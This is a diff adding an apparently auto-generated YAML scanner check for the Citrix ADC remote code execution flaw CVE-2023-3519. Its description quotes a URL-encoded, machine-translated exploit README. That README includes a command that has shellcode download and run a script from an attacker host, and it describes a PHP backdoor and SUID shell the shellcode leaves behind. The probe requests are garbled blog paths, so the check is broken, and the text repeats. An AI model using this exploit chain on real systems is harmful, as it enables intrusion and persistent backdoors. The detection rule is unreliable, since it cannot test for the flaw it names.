@@ -1,0 +1,119 @@
+Id:
+VulnIde: 'vuln-Tss-6441'
+Name: 'Citrix ADC/Gateway 远程代码执行漏洞（CVE-2023-3519）'
+CVEId: 'CVE-2023-3519'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/blog/analysis-exploitation-cve-2023-3519）。'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/blog/analysis-exploitation-cve-2023-3519'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Citrix ADC/Gateway 远程代码执行漏洞（CVE-2023-3519）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ECitrix ADC RCE CVE-2023 - 3519%3C/h1%3E
+  %3Cp%3E此漏洞利用了思杰VP 13.1-48.47的地址和外壳代码。有关完整的文章，请单击[此处]（https://bishopfox.com/blog/analysis-exploitation-cve-2023-3519）。%3C/p%3E
+  %3Ch3%3E用途%3C/h3%3E
+  %3Cp%3E需要NASM来构建shellcode。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ sudo apt install nasm
+  %3C/pre%3E
+  %3Cp%3E所包含的shell代码将从远程http（s）服务器下载并运行shell脚本。该脚本接受3个参数：目标主机、目标端口和shell脚本有效负载的URL。此仓库中包含一个示例有效负载，该负载在清理之前运行“id”和“uname -a”。%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E$ echo 'id' > a
+  $ python3 -m http.server &
+  $ python3 cve-2023-3519.py victim.com 443 attack.er:8000/a
+  %3C/pre%3E
+  %3Cp%3EURL必须足够短，以容纳shellcode缓冲区，如果太长，您将收到警告。%3C/p%3E
+  %3Ch3%3EShellcode文物%3C/h3%3E
+  %3Cp%3Eshellcode将在'/var/netscaler/logon/a.php '中创建一个PHP后门，并在'/bin/sh '上设置SUID位。包含的“sh”有效负载显示了自动清理这些工件的示例。另请注意，shellcode不会关闭其文件描述符，因此过度重复利用可能会导致资源耗尽。%3C/p%3E
+  %3Ch3%3E适应其他版本%3C/h3%3E
+  %3Cp%3E对于基于FreeBSD的思杰目标，您应该只需要找到3个值：保存的返回指针的偏差、' jmp rSP ' opp小工具（或等效的东西，例如' push rSP; ret;'）以及要跳转到的地址以避免崩溃。这些参数均在“cve-2023-3519.py”顶部附近硬编码。%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Citrix ADC RCE CVE-2023-3519
+  This exploit uses addresses and shellcode for Citrix VPX 13.1-48.47. For the full writeup, click [here](https://bishopfox.com/blog/analy
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-13605）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=113605
+  https://github.com/passwa11/CVE-2023-3519
+  https://{}:{}/logon/a.php
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Citrix ADC/Gateway 远程代码执行漏洞（CVE-2023-3519）
+    Description: |
+      【语料描述】Citrix ADC/Gateway 远程代码执行漏洞（CVE-2023-3519）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ECitrix ADC RCE CVE-2023 - 3519%3C/h1%3E
+      %3Cp%3E此漏洞利用了思杰VP 13.1-48.47的地址和外壳代码。有关完整的文章，请单击[此处]（https://bishopfox.com/blog/analysis-exploitation-cve-2023-3519）。%3C/p%3E
+      %3Ch3%3E用途%3C/h3%3E
+      %3Cp%3E需要NASM来构建shellcode。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ sudo apt install nasm
+      %3C/pre%3E
+      %3Cp%3E所包含的shell代码将从远程http（s）服务器下载并运行shell脚本。该脚本接受3个参数：目标主机、目标端口和shell脚本有效负载的URL。此仓库中包含一个示例有效负载，该负载在清理之前运行“id”和“uname -a”。%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E$ echo 'id' > a
+      $ python3 -m http.server &
+      $ python3 cve-2023-3519.py victim.com 443 attack.er:8000/a
+      %3C/pre%3E
+      %3Cp%3EURL必须足够短，以容纳shellcode缓冲区，如果太长，您将收到警告。%3C/p%3E
+      %3Ch3%3EShellcode文物%3C/h3%3E
+      %3Cp%3Eshellcode将在'/var/netscaler/logon/a.php '中创建一个PHP后门，并在'/bin/sh '上设置SUID位。包含的“sh”有效负载显示了自动清理这些工件的示例。另请注意，shellcode不会关闭其文件描述符，因此过度重复利用可能会导致资源耗尽。%3C/p%3E
+      %3Ch3%3E适应其他版本%3C/h3%3E
+      %3Cp%3E对于基于FreeBSD的思杰目标，您应该只需要找到3个值：保存的返回指针的偏差、' jmp rSP ' opp小工具（或等效的东西，例如' push rSP; ret;'）以及要跳转到的地址以避免崩溃。这些参数均在“cve-2023-3519.py”顶部附近硬编码。%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Citrix ADC RCE CVE-2023-3519
+      This exploit uses addresses and shellcode for Citrix VPX 13.1-48.47. For the full writeup, click [here](https://bishopfox.com/blog/analy
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-13605）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-13605)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-13605). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
